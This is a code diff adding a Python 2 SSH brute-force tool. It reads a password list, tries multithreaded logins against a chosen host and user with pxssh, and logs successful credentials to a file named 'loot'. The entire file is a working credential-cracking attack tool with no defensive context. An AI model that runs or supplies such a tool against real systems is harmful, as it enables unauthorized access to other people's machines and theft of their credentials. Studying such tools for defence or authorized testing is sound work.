@@ -1,0 +1,85 @@
+#!/usr/bin/python2
+
+import sys          # I added this for my changes
+import socket       # I added this for my changes
+import optparse
+import time
+import pexpect.pxssh as pxssh
+from threading import Thread, BoundedSemaphore
+
+maxConnections = 20
+connection_lock = BoundedSemaphore(value=maxConnections)
+Found = False
+TimeOuts = 0
+Fails = 0
+
+def connect(host, user, password, port, release):
+    global Found
+    global Fails
+    global TimeOuts
+    try:
+        s = pxssh.pxssh()
+        s.login(host, user, password, port=port)
+        print('[+] Password Found: ' + password + '\n')
+        Found = True
+        loot = open('loot','a')
+        hostaddr = user + '@' + socket.gethostbyname(host)
+        loot.write('Host: ' + hostaddr + '\n')
+        loot.write('Pass: ' + password + '\n\n')
+        loot.close()
+    except Exception, e:
+        if 'read_nonblocking' in str(e):
+            TimeOuts += 1
+            time.sleep(5)
+            connect(host, user, password, port, False)
+        elif 'synchronize with original prompt' in str(e):
+            time.sleep(1)
+            connect(host, user, password, port, False)
+    finally:
+        if release: connection_lock.release()
+
+def main():
+    parser = optparse.OptionParser('usage: ' + sys.argv[0] +    \
+        ' -H <tgt-host> -u <user> -f <pw-list> [-p port] ')
+    parser.add_option('-H', dest='tgtHost', type='string',      \
+        help='Specify target host')
+    parser.add_option('-f', dest='passwdFile', type='string',   \
+        help='Specify password file')
+    parser.add_option('-u', dest='user', type='string',         \
+        help='Specify the user')
+    parser.add_option('-p', dest='port', type='string',         \
+        help='Specify the ssh port')
+
+    (options, args) = parser.parse_args()
+    host = options.tgtHost
+    passwdFile = options.passwdFile
+    user = options.user
+    port = options.port
+
+    if host == None and passwdFile == None and user == None:
+        host        = raw_input('Specify target host: ')
+        passwdFile  = raw_input('Specify password file: ')
+        user        = raw_input('Specify ssh user account: ')
+    if not (host and passwdFile and user):
+        print parser.usage
+        exit(0)
+    if not port:
+        port = 22
+
+    fn = open(passwdFile, 'r')
+    for line in fn.readlines():
+        if Found:
+            print "[*] Exiting: Password Found"
+            exit(0)
+        if TimeOuts > 5:
+            print "[!] Exiting: Too Many Socket Timeouts"
+            exit(0)
+        connection_lock.acquire()
+        password = line.strip('\r').strip('\n')
+        print "[-] Testing: "+str(password)
+        t = Thread(target=connect, args=(host,user,password,port,True))
+        t.start()
+
+if __name__ == '__main__':
+    main()
+
